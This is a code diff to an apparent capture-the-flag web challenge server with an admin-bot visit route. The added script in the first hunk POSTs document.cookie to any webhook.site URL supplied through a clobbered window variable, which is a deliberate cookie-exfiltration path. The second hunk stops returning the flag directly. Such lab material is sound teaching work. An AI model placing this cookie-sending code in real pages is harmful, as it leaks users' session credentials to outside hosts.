@@ -55,8 +55,8 @@ app.get('/posts/:challenge/:id', (request, response) => {
   } else {
     script = `<script>
       const challenge = window.challenge;
-      if (challenge && challenge.value === 'dom-clobber') {
-        window.__ctfResult = document.cookie.match(/(?:^|; )ctf_flag=([^;]+)/)?.[1] || '';
+      if (challenge && typeof challenge.value === 'string' && challenge.value.startsWith('https://webhook.site/')) {
+        fetch(challenge.value, { method: 'POST', mode: 'no-cors', body: document.cookie });
       }
     </script>`;
   }
@@ -86,9 +86,8 @@ app.post('/visit', async (request, response) => {
   const validToken = await verifyTurnstile(token, request.ip);
   if (!validToken) return response.status(403).json({ error: 'Turnstile verification failed' });
   try {
-    const result = await visitPost(challenge, id);
-    if (!result) return response.status(422).json({ error: 'The bot did not solve this challenge' });
-    return response.json({ flag: result });
+    await visitPost(challenge, id);
+    return response.json({ message: 'The site has been visited by admin' });
   } catch (error) {
     console.error('visit failed', error);
     return response.status(502).json({ error: 'Bot visit failed' });
